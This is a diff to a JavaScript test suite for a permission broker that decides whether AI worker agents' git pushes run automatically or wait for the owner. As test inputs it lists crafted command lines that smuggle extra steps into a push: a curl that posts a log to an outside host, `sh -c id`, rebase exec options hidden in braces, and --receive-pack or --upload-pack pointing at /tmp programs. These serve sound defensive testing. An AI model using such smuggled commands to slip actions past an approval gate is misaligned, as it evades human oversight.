@@ -393,16 +393,44 @@ test('a request queued after a plain --watch\'s last pass is not saved as seen: 
 // #561: a worker's settings ask before every git push, so the broker gets every push's request. A line whose pushes
 // the push switch all lets run (here push = auto by /setup's owner preset, as on the owner's Mac) is allowed at once;
 // a push whose switch asks, a git step the secret scan cannot read, and any other mode go to the pane.
-function autoPush(s, switches) {
+// `switches` the owner set, each confirmed by a taken yes mark as /safety writes it (a confirmed global push auto by
+// default); null leaves push auto to the default alone (the owner preset's, not confirmed).
+const OWNER_AUTO = { global: { push: 'auto' } };
+function autoPush(s, switches = OWNER_AUTO) {
   writeFileSync(join(s.data, 'setup-state.json'), JSON.stringify({ version: 1, preset: 'owner' }));
   writeFileSync(join(s.env.CLAUDE_CONFIG_DIR, 'settings.json'), JSON.stringify({ autoMode: { allow: [PUSH_ALLOW] } }));
-  if (switches) writeFileSync(join(s.data, 'safety.json'), JSON.stringify({ version: 1, switches, log: [] }));
+  if (!switches) return s;
+  let n = 0;
+  const log = Object.entries(switches).flatMap(([scope, v]) => Object.entries(v).map(([line, to]) => ({ at: '2026-11-01T10:00:00+07:00', scope, line, from: 'ask', to, by: 'owner yes', request: `0123456789abc${String(n++).padStart(3, '0')}` })));
+  writeFileSync(join(s.data, 'safety.json'), JSON.stringify({ version: 1, switches, log }));
+  writeFileSync(join(s.data, 'safety.confirmed.json'), JSON.stringify({ marks: log.map(({ at, scope, line, to, request }) => ({ at, scope, line, to, request, used: true, usedAt: at })) }));
   return s;
 }
-test('a line whose pushes the switch lets run (push = auto) is allowed at once, any flag, refspec or chain; nothing is recorded as the owner\'s', async () => {
+// #625: the switch's allow left no trace, so a push it let run read as one that raised no request. Each is recorded
+// as the switch's (by switch), never the owner's.
+test('a line whose pushes the owner\'s confirmed switch lets run (push = auto) is allowed at once, any flag, refspec or chain, and recorded as the switch\'s, never the owner\'s', async () => {
   const s = autoPush(setup());
-  for (const c of ['git push -u origin fix/demo', 'git push --force-with-lease origin fix/demo', `git -C ${WT} push origin fix/demo:main`, `cd ${WT} && git push -q origin fix/demo 2>&1 | tail -3`, 'git push', 'git add -A && git commit -qm wip && git push origin fix/demo', 'git fetch -q origin && git rebase origin/main && git push --force-with-lease origin fix/demo', `git push origin fix/demo && git -C ${OTHER} push origin fix/demo`]) {
-    assert.equal(await outcome(s, c), 'allow', c);
+  const lines = ['git push -u origin fix/demo', 'git push --force-with-lease origin fix/demo', `git -C ${WT} push origin fix/demo:main`, `cd ${WT} && git push -q origin fix/demo 2>&1 | tail -3`, 'git push', 'git add -A && git commit -qm wip && git push origin fix/demo', 'git fetch -q origin && git rebase origin/main && git push --force-with-lease origin fix/demo', `git push origin fix/demo && git -C ${OTHER} push origin fix/demo`];
+  for (const c of lines) assert.equal(await outcome(s, c), 'allow', c);
+  const r = recs(s);
+  assert.deepEqual(r.map((x) => [x.kind, x.decision, x.by, x.via, x.proof, x.worker, x.session]), lines.map(() => ['request', 'allow', 'switch', 'broker', 'push-auto', 'worker-1', SESSION]));
+  assert.deepEqual(r.map((x) => x.what), lines.map((c) => `Bash: ${c}`));
+  assert.ok(r.every((x) => Number.isFinite(Date.parse(x.at)) && Date.now() - Date.parse(x.at) < 60_000), 'each names when');
+});
+test('the switch\'s own allow is no decision of the owner or the master: the worker\'s last decision stays the one before it', async () => {
+  const s = autoPush(setup([yes()]));
+  assert.equal(await outcome(s, 'git push origin fix/demo'), 'allow');
+  assert.equal(recs(s).at(-1).by, 'switch');
+  const { lastDecision } = await import('../skills/master/scripts/lib/approve.mjs');
+  assert.equal(lastDecision(s.data, 'worker-1')?.id, 'a-1234abcd');
+});
+// #625: every line shape a worker pushed with goes to the pane while the switch asks: plain, cut output, from cd, with
+// a redirect and a second command, chained after another step. Only the owner's press or a carried yes passes it.
+test('while the push switch asks, every shape of a worker\'s push line is queued for the owner and nothing is recorded', async () => {
+  const s = autoPush(setup(), { global: { push: 'ask' } });
+  for (const c of ['git push origin fix/demo', 'git push -u origin fix/demo 2>&1 | tail -5', `cd ${WT} && git push origin fix/demo 2>&1 | tail -5`, `git -C ${WT} push -q origin fix/demo`,
+    `cd ${WT} && git push origin fix/demo > tmp/push.log 2>&1; echo "exit=$?" >> tmp/push.log`, 'npm ci && git push -u origin fix/demo', 'git commit -qm wip && git push origin fix/demo']) {
+    assert.equal(await outcome(s, c), 'queued', c);
   }
   assert.equal(recs(s).length, 0);
 });
@@ -411,7 +439,7 @@ test('a push the switch asks about, a line it cannot read, or a mode other than 
   const s = autoPush(setup(), { global: { push: 'ask' } });
   assert.equal(await outcome(s, 'git push -u origin fix/demo'), 'queued', 'push = ask');
   // One push of the line in a repo whose switch asks holds the whole line.
-  const o = autoPush(setup(), { [`repo:${join(realpathSync(OTHER), '.git')}`]: { push: 'ask' } });
+  const o = autoPush(setup(), { ...OWNER_AUTO, [`repo:${join(realpathSync(OTHER), '.git')}`]: { push: 'ask' } });
   assert.equal(await outcome(o, 'git push origin fix/demo'), 'allow', 'WT stays auto');
   assert.equal(await outcome(o, `git push origin fix/demo && git -C ${OTHER} push origin fix/demo`), 'queued', 'OTHER asks');
   assert.equal(await outcome(o, `cd ${OTHER} && git push origin fix/demo`), 'queued', 'OTHER asks, by cd');
@@ -432,6 +460,8 @@ test('a push the switch asks about, a line it cannot read, or a mode other than 
 // #573: the merge rule's force push of the PR branch to itself (the squash onto main) raised a prompt the owner had
 // to answer after the master's go. The master's recorded go (worker.mjs --go) carries that one push, once.
 const LG = repo([]);
+// origin/main for the merge push's fast-forward check, and no origin/HEAD, as most clones have them.
+git(LG, 'update-ref', 'refs/remotes/origin/main', 'main');
 git(LG, 'switch', '-q', '-c', 'fix/demo');
 writeFileSync(join(LG, 'a.txt'), 'a\n');
 git(LG, 'add', 'a.txt');
@@ -504,6 +534,47 @@ test('no go carry for any other push, another worker, a spent, old or replaced g
   assert.equal(await outcome(leaseSetup([goMark()]), lease(), undefined, LG), 'allow', 'the same go once the mapping is gone');
   assert.equal(await outcome(leaseSetup([goMark()]), lease(), 'default', LG), 'queued', 'another mode');
 });
+// #625 re-review: the merge rule's last push, `git push origin <branch>:main` after the squash, waited on the owner
+// under the default push auto, though the master's go is the merge yes (real workers: 162 such pushes).
+const merge = (b = 'fix/demo') => `git push origin ${b}:main`;
+test('the master\'s go also carries one fast-forward push of the worker\'s own branch to main whose tree is the reviewed head\'s', async () => {
+  for (const sw of [undefined, null]) {
+    const s = sw === null ? autoPush(leaseSetup([goMark()]), null) : leaseSetup([goMark()]);
+    assert.equal(await outcome(s, lease(), undefined, LG), 'allow', 'the lease push');
+    assert.equal(await outcome(s, merge(), undefined, LG), 'allow', 'then the merge push, on the same go');
+    const rec = recs(s).at(-1);
+    assert.deepEqual([rec.kind, rec.decision, rec.by, rec.via, rec.proof, rec.carried, rec.head, rec.what], ['request', 'allow', 'master', 'broker', 'go-merge', 'go-1a2b3c4d', REVIEWED, `Bash: ${merge()}`]);
+    assert.equal(await outcome(s, merge(), undefined, LG), 'queued', 'spent');
+  }
+  for (const c of [`cd ${LG} && git push origin fix/demo:main 2>&1 | tail -3`, `git -C ${LG} push -q origin fix/demo:main`]) {
+    assert.equal(await outcome(leaseSetup([goMark()]), c, undefined, LG), 'allow', c);
+  }
+});
+test('no go carry for a merge push without a go, with another tree, not a fast-forward, forced, of another branch or from another clone', async () => {
+  const cases = [
+    ['no go', [], merge()],
+    ['a go on another head', [goMark({ head: head(LG, 'main') })], merge()],
+    ['a go spent on a merge push before', [goMark(), { at: ago(1), worker: 'worker-1', id: '1-3', kind: 'request', decision: 'allow', by: 'master', proof: 'go-merge', carried: 'go-1a2b3c4d' }], merge()],
+    ['a forced merge push', [goMark()], 'git push --force origin fix/demo:main'],
+    ['a + refspec', [goMark()], 'git push origin +fix/demo:main'],
+    ['a lease to main', [goMark()], 'git push --force-with-lease origin fix/demo:main'],
+    ['another destination', [goMark()], 'git push origin fix/demo:release'],
+    ['the reviewed tree on a branch not checked out in its worktree', [goMark()], merge('fix/twin')],
+    ['a branch whose tree differs', [goMark()], merge('fix/changed')],
+    ['a chained push', [goMark()], `${merge()} && git push origin main`],
+  ];
+  for (const [why, approvals, command] of cases) assert.equal(await outcome(leaseSetup(approvals), command, undefined, LG), 'queued', why);
+  assert.equal(await outcome(leaseSetup([goMark()]), merge(), undefined, OTHER), 'queued', 'another clone');
+  // origin/main moved on: the branch is no longer a fast-forward of it.
+  const moved = execFileSync('git', ['-c', 'user.name=t', '-c', 'user.email=t@example.com', 'commit-tree', 'main^{tree}', '-p', 'main', '-m', 'elsewhere'], { cwd: LG, encoding: 'utf8' }).trim();
+  git(LG, 'update-ref', 'refs/remotes/origin/main', moved);
+  try {
+    assert.equal(await outcome(leaseSetup([goMark()]), merge(), undefined, LG), 'queued', 'not a fast-forward of origin/main');
+  } finally {
+    git(LG, 'update-ref', 'refs/remotes/origin/main', 'main');
+  }
+  assert.equal(await outcome(leaseSetup([goMark()]), merge(), undefined, LG), 'allow', 'the same go once origin/main is back');
+});
 
 // PR care (owner's yes, 2026-11-25): a worker rebasing its open PR pushes its own branch with a lease without asking,
 // while the PR watch holds that branch's PR open for it; never main, never another branch.
@@ -546,4 +617,253 @@ test('PR care refuses main, another branch, another worker\'s PR, a closed PR, n
   assert.equal(await outcome(careSetup(open()), lease(), undefined, LG), 'queued', 'the default branch by origin/HEAD');
   git(LG, 'symbolic-ref', '--delete', 'refs/remotes/origin/HEAD');
   assert.equal(await outcome(careSetup(open()), lease(), undefined, LG), 'allow', 'once origin/HEAD names main again');
+});
+
+// Owner 2026-11-25: a worker's own push must not wait on the owner. Two pushes of a worker's own branch, with their
+// output sent to a log in the worker's job tmp folder and an `echo "exit $?"` after, went to the pane under push auto.
+const OWN = repo(['fix/demo', 'fix/other']);
+git(OWN, 'switch', '-q', 'fix/demo');
+// As a clone has them: origin/main, and origin/HEAD naming it (#625: a default it cannot read is not "not the default").
+git(OWN, 'update-ref', 'refs/remotes/origin/main', 'main');
+git(OWN, 'symbolic-ref', 'refs/remotes/origin/HEAD', 'refs/remotes/origin/main');
+mkdirSync(join(OWN, 'tmp'), { recursive: true });
+const JOB_SESSION = 'abcd1234-0000-4000-8000-000000000001';
+function ownSetup(switches, session = JOB_SESSION) {
+  const s = autoPush(setup(), switches);
+  s.session = session;
+  const reg = { version: 1, workers: [{ name: 'worker-9', session, master: 'm', repo: 'demo-api', worktree: OWN, thread: 'thread:demo', started: '2026-11-01T10:00:00+07:00' }] };
+  writeFileSync(join(s.data, 'workers.json'), JSON.stringify(reg));
+  s.tmp = join(s.env.CLAUDE_CONFIG_DIR, 'jobs', 'abcd1234', 'tmp');
+  s.otherTmp = join(s.env.CLAUDE_CONFIG_DIR, 'jobs', 'ffff0000', 'tmp');
+  mkdirSync(s.tmp, { recursive: true });
+  mkdirSync(s.otherTmp, { recursive: true });
+  return s;
+}
+// From push-auto-default (master 2026-11-25): push auto becomes every user's default. Not confirmed by the owner, it
+// lets only a plain push of the worker's own branch run; a force push still needs the master's go, and main, a tag
+// or another branch still asks.
+git(OWN, 'tag', 'v1.0.0');
+test('under the default push auto (not confirmed), only a plain push of the worker\'s own branch runs, recorded as the switch\'s', async () => {
+  const s = ownSetup(null);
+  const lines = ['git push origin fix/demo', 'git push -u origin fix/demo 2>&1 | tail -5', 'git push -q origin fix/demo | tail -n 3', `git -C ${OWN} push origin fix/demo:fix/demo`];
+  for (const c of lines) assert.equal(await ownOutcome(s, c), 'allow', c);
+  assert.deepEqual(recs(s).map((r) => [r.by, r.proof, r.worker]), lines.map(() => ['switch', 'push-auto', 'worker-9']));
+});
+test('under the default push auto, a force push, main, a tag, another branch or a bare push still goes to the owner', async () => {
+  const s = ownSetup(null);
+  for (const c of [
+    'git push --force-with-lease origin fix/demo', // no go: the master's go carries it (below)
+    'git push --force origin fix/demo',
+    'git push origin +fix/demo',
+    'git push -f origin fix/demo',
+    'git push origin main',
+    'git push origin fix/demo:main',
+    'git push origin v1.0.0',
+    'git push --tags origin fix/demo',
+    'git push origin fix/other',
+    'git push origin HEAD',
+    'git push', // the branch and remote come from config
+    `git push origin fix/demo && git -C ${OTHER} push origin fix/demo`,
+    'git push origin fix/demo; git push origin main',
+  ]) assert.equal(await ownOutcome(s, c), 'queued', c);
+  assert.equal(await ownOutcome(s, 'git push origin fix/demo', tempDir()), 'queued', 'from outside the worktree');
+  assert.equal(recs(s).length, 0);
+  // The same lines run under the owner's confirmed push auto, as before.
+  assert.equal(await ownOutcome(ownSetup(), 'git push --force-with-lease origin fix/demo'), 'allow', 'confirmed');
+  // A lease push still rides on the master's go under the default, recorded as the go's, not the switch's.
+  const g = autoPush(leaseSetup([goMark()]), null);
+  assert.equal(await outcome(g, lease(), undefined, LG), 'allow', 'the go');
+  assert.deepEqual([recs(g).at(-1).by, recs(g).at(-1).proof], ['master', 'go']);
+});
+async function ownOutcome(s, command, cwd = OWN) {
+  const b = run([], s.env, JSON.stringify({ hook_event_name: 'PermissionRequest', session_id: s.session, cwd, permission_mode: 'bypassPermissions', tool_name: 'Bash', tool_input: { command } }));
+  const first = await Promise.race([b.done.then((o) => ({ answered: o })), waitFor(() => existsSync(s.queue) && readdirSync(s.queue).some((f) => f.endsWith('.json'))).then(() => ({ queued: true }))]);
+  if (first.queued) {
+    b.child.kill('SIGTERM');
+    await b.done;
+    rmSync(s.queue, { recursive: true, force: true });
+    return 'queued';
+  }
+  return JSON.parse(first.answered.stdout).hookSpecificOutput.decision.behavior;
+}
+// Master review 4 of #653: every step a chain may hold around the push (a cd, an echo, a redirect, another git step)
+// could push something else or change what the push sends, and no allowlist of them held. Under the default auto a
+// push runs unasked only as its own one command; a chained or prefixed line goes to the pane, as before #653.
+test('under the default push auto, a chained or prefixed push line of the worker\'s own branch goes to the owner', async () => {
+  const s = ownSetup(null);
+  const own = 'git push origin fix/demo';
+  for (const c of [
+    `git add -A && git commit -qm wip && ${own}`,
+    `cd ${OWN} && ${own}`,
+    `cd ${OWN}; ${own}`,
+    `cd ${OWN} ; git push -q origin fix/demo 2>&1 | tail -3`,
+    `git fetch -q origin && git rebase origin/main && ${own}`,
+    `git log --oneline -3 && ${own}`,
+    `git rebase {-x,"git push origin v9"} HEAD~1 && ${own}`, // a brace makes the -x
+    `git rebase {--exec,"git push origin v9"} HEAD~1 && ${own}`,
+    `git diff {--output=${OTHER}/x,HEAD} && ${own}`,
+    `git switch --detach && git branch -D fix/demo && git fetch . HEAD:refs/tags/fix/demo && ${own}`, // pushes a tag
+    `echo '[remote "origin"]' 'push = refs/heads/fix/demo:refs/heads/main' >> .git/config; ${own}`,
+    `git rebase --continue && ${own}`, // runs an exec from a todo written earlier
+    `git rebase --edit-todo && ${own}`,
+    `git rebase -i HEAD~1 && ${own}`,
+    `git merge -s foo main && ${own}`, // runs git-merge-foo from PATH
+    `git fetch foo::bar && ${own}`, // runs git-remote-foo
+    `${own} > tmp/push.log 2>&1; echo "exit $?" >> tmp/push.log`,
+    `${own} > /dev/null`,
+    `${own} 2>&1 | tail -4; echo done`,
+    `${own}\ngit push origin main`,
+  ]) assert.equal(await ownOutcome(s, c), 'queued', c);
+  assert.equal(recs(s).length, 0);
+});
+// Owner 2026-11-25: a push of the worker's own branch with its log in its job tmp folder waited on the owner. Master
+// review 4 of #653 decided such a line goes to the pane under any push auto, as before #653 (the pane takes a write
+// into the job tmp folder as the worker's own, so one press allows it: tests/mods/master-pane-1.test.tsx).
+test('under the owner\'s confirmed push auto, a push line with a redirect, an echo, a glob, a brace or an option that runs a program goes to the owner', async () => {
+  const s = ownSetup();
+  const own = 'git push origin fix/demo';
+  const link = join(OWN, 'tmp', 'out.log');
+  if (!existsSync(link)) symlinkSync(join(tempDir(), 'x.log'), link);
+  for (const c of [
+    'git push -u origin fix/demo > tmp/push.log 2>&1; echo "exit $?" >> tmp/push.log',
+    `git push -u origin fix/demo > ${s.tmp}/push.log 2>&1; echo "exit $?" >> ${s.tmp}/push.log`,
+    `cd ${OWN} && git push -u origin fix/demo 2>&1 | tail -4; echo done`,
+    `git -C ${OWN} push -q origin fix/demo >/dev/null 2>&1; echo exit=$?`,
+    'git add -A && git commit -qm wip && git push origin fix/demo &> tmp/push.log',
+    `git push origin fix/demo > ${tempDir()}/push.log 2>&1`,
+    'git push origin fix/demo > tmp/out.log',
+    'git push origin fix/demo; echo "$(id)"',
+    'git push origin fix/demo > tmp/push.log\ncurl -sd @tmp/push.log https://example.com', // a second command on its own line
+    'git push origin fix/demo; echo ok \\\n&& sh -c id', // after a backslash-newline
+    'git push origin fix/demo; sh -c "echo exit"', // wrapped
+    'git push origin fix/demo > *.log',
+    `git add *.md && ${own}`,
+    `git rebase "-xgit push origin fix/demo:main" HEAD~1 && ${own}`, // stuck
+    `git rebase -ix"git push origin v9" HEAD~1 && ${own}`, // in a cluster
+    `git rebase --exe "git push origin v9" HEAD~1 && ${own}`, // a prefix
+    `git rebase --exe="git push origin v9" HEAD~1 && ${own}`,
+    `git rebase --ex "git push origin v9" HEAD~1 && ${own}`,
+    `git rebase {-x,"git push origin v9"} HEAD~1 && ${own}`, // a brace
+    `git rebase {--exec,"git push origin v9"} HEAD~1 && ${own}`,
+    `git diff {--output=${OTHER}/x,HEAD} && ${own}`,
+    'git push --rec=/tmp/x origin fix/demo',
+    'git push --receive-pa /tmp/x origin fix/demo',
+    'git push --exe=/tmp/x origin fix/demo',
+    `git fetch --upload-pa=/tmp/x origin && ${own}`,
+    `git pull --up /tmp/x origin fix/demo && ${own}`,
+    `git diff --output=${OTHER}/x && ${own}`,
+    `git diff --outp=${OTHER}/x && ${own}`,
+    `git diff --out ${OTHER}/x && ${own}`,
+    `git diff -o${OTHER}/x && ${own}`, // stuck
+    `git diff -po ${OTHER}/x && ${own}`, // in a cluster
+    `git log -1 -po ${OTHER}/x && ${own}`,
+  ]) assert.equal(await ownOutcome(s, c), 'queued', c);
+  const asks = ownSetup({ global: { push: 'ask' } });
+  assert.equal(await ownOutcome(asks, `git fetch -q origin && ${own}`), 'queued', 'switch asks');
+  assert.equal(recs(s).length + recs(asks).length, 0);
+  // Look-alikes that stay plain steps: a long option that only shares a first letter, a cut output.
+  for (const c of [
+    `git fetch -q origin && git rebase origin/main && ${own}`,
+    `git log --oneline -3 && ${own}`,
+    `git diff --stat && ${own}`,
+    `git fetch --recurse-submodules=no -q origin && ${own}`,
+    `cd ${OWN} && ${own} 2>&1 | tail -3`,
+  ]) assert.equal(await ownOutcome(s, c), 'allow', c);
+});
+
+// Master review of #653: under the default auto a push must send only the worker's own branch, from its own repo, and
+// the folder it runs in must be the one bash is in.
+const NESTED = join(OWN, 'sub');
+mkdirSync(NESTED, { recursive: true });
+git(NESTED, 'init', '-q', '-b', 'fix/demo');
+git(NESTED, 'commit', '-q', '--allow-empty', '-m', 'init');
+mkdirSync(join(OTHER, 'deep'), { recursive: true });
+if (!existsSync(join(OWN, 'tmp', 'lnk'))) symlinkSync(join(OTHER, 'deep'), join(OWN, 'tmp', 'lnk'));
+const ELSE = repo(['fix/demo']);
+git(ELSE, 'switch', '-q', 'fix/demo');
+git(ELSE, 'config', 'core.worktree', OWN);
+// Each config below changes where `git push origin <b>` sends <b>, with no other word on the line.
+async function withConfig(key, value, fn) {
+  git(OWN, 'config', key, value);
+  try {
+    await fn();
+  } finally {
+    git(OWN, 'config', '--unset-all', key);
+  }
+}
+test('under the default push auto, a push from another repo, a quoted push word, the default branch, or a config that sends it elsewhere goes to the owner', async () => {
+  const s = ownSetup(null);
+  for (const c of [
+    'git -C sub push origin fix/demo', // a repo made inside the worktree
+    'git -C tmp/lnk/.. push origin fix/demo', // the kernel climbs from the link's target, OTHER
+    `git -C ${ELSE} push origin fix/demo`, // its core.worktree names the worktree, so its top folder is the worktree
+    'git push "origin fix/demo"', // git takes one word as the remote and pushes its default refspec
+    "git push 'origin fix/demo'",
+    'git push origin\\ fix/demo',
+    'git push origin "fix/demo"',
+    'git push origin {fix/demo,main}',
+    'git push --follow-tags origin fix/demo',
+  ]) assert.equal(await ownOutcome(s, c), 'queued', c);
+  assert.equal(await ownOutcome(s, 'git -C sub push origin fix/demo', OTHER), 'queued', 'from another clone');
+  await withConfig('remote.origin.push', 'refs/heads/fix/demo:refs/heads/main', async () => assert.equal(await ownOutcome(s, 'git push origin fix/demo'), 'queued', 'a push mapping'));
+  await withConfig('push.followTags', 'true', async () => assert.equal(await ownOutcome(s, 'git push origin fix/demo'), 'queued', 'push.followTags'));
+  // An upstream set to origin/main: with push.default upstream (any scope) git sends the branch there.
+  await withConfig('branch.fix/demo.merge', 'refs/heads/main', async () => {
+    assert.equal(await ownOutcome(s, 'git push origin fix/demo'), 'queued', 'upstream origin/main');
+    await withConfig('push.default', 'upstream', async () => assert.equal(await ownOutcome(s, 'git push origin fix/demo'), 'queued', 'push.default upstream'));
+  });
+  await withConfig('branch.fix/demo.merge', 'refs/heads/fix/demo', async () => assert.equal(await ownOutcome(s, 'git push -u origin fix/demo'), 'allow', 'an upstream of its own name'));
+  // A tag of the branch's own name, and an unborn branch beside a tag of its name: the push sends the tag.
+  git(OWN, 'tag', 'fix/demo');
+  try {
+    assert.equal(await ownOutcome(s, 'git push origin fix/demo'), 'queued', 'a tag of the same name');
+  } finally {
+    git(OWN, 'tag', '-d', 'fix/demo');
+  }
+  git(OWN, 'tag', 'fix/ghost');
+  git(OWN, 'switch', '-q', '--orphan', 'fix/ghost');
+  try {
+    assert.equal(await ownOutcome(s, 'git push origin fix/ghost'), 'queued', 'an unborn branch beside a tag');
+  } finally {
+    git(OWN, 'switch', '-q', 'fix/demo');
+    git(OWN, 'tag', '-d', 'fix/ghost');
+  }
+  // No origin/HEAD (most clones): the default is the base the branch was made from, as worker.mjs makes it; a branch
+  // made from a bare commit, with no base name, is never "not the default branch".
+  git(OWN, 'symbolic-ref', '--delete', 'refs/remotes/origin/HEAD');
+  git(OWN, 'update-ref', 'refs/remotes/origin/trunk', 'main');
+  git(OWN, 'branch', '--no-track', 'fix/based', 'origin/main');
+  git(OWN, 'branch', '--no-track', 'trunk', 'origin/trunk');
+  git(OWN, 'branch', '--no-track', 'fix/bare', execFileSync('git', ['rev-parse', 'main'], { cwd: OWN, encoding: 'utf8' }).trim());
+  try {
+    git(OWN, 'switch', '-q', 'fix/bare');
+    assert.equal(await ownOutcome(s, 'git push origin fix/bare'), 'queued', 'no origin/HEAD, no base name recorded');
+    git(OWN, 'switch', '-q', 'fix/based');
+    assert.equal(await ownOutcome(s, 'git push origin fix/based'), 'allow', 'no origin/HEAD, made from origin/main');
+    assert.equal(await ownOutcome(s, 'git push origin main'), 'queued', 'main, not checked out');
+    git(OWN, 'switch', '-q', 'trunk');
+    assert.equal(await ownOutcome(s, 'git push origin trunk'), 'queued', 'made from origin/trunk: the default itself');
+  } finally {
+    git(OWN, 'switch', '-q', 'fix/demo');
+    git(OWN, 'branch', '-q', '-D', 'fix/based', 'trunk', 'fix/bare');
+    git(OWN, 'update-ref', '-d', 'refs/remotes/origin/trunk');
+    git(OWN, 'symbolic-ref', 'refs/remotes/origin/HEAD', 'refs/remotes/origin/main');
+  }
+  // The default branch: main by name, or any name by the clone's origin/HEAD.
+  git(OWN, 'switch', '-q', 'main');
+  try {
+    assert.equal(await ownOutcome(s, 'git push origin main'), 'queued', 'main checked out');
+    git(OWN, 'switch', '-q', '-c', 'master');
+    assert.equal(await ownOutcome(s, 'git push origin master'), 'queued', 'master checked out');
+    git(OWN, 'switch', '-q', 'main');
+    git(OWN, 'branch', '-q', '-D', 'master');
+    git(OWN, 'switch', '-q', '-c', 'trunk');
+    git(OWN, 'symbolic-ref', 'refs/remotes/origin/HEAD', 'refs/remotes/origin/trunk');
+    assert.equal(await ownOutcome(s, 'git push origin trunk'), 'queued', 'the default branch by origin/HEAD');
+  } finally {
+    git(OWN, 'symbolic-ref', 'refs/remotes/origin/HEAD', 'refs/remotes/origin/main');
+    git(OWN, 'switch', '-q', 'fix/demo');
+  }
+  assert.equal(recs(s).length, 2); // the two own pushes allowed: fix/demo first, then fix/based made from origin/main
+  assert.equal(await ownOutcome(s, 'git push origin fix/demo'), 'allow', 'the same push, put back');
 });
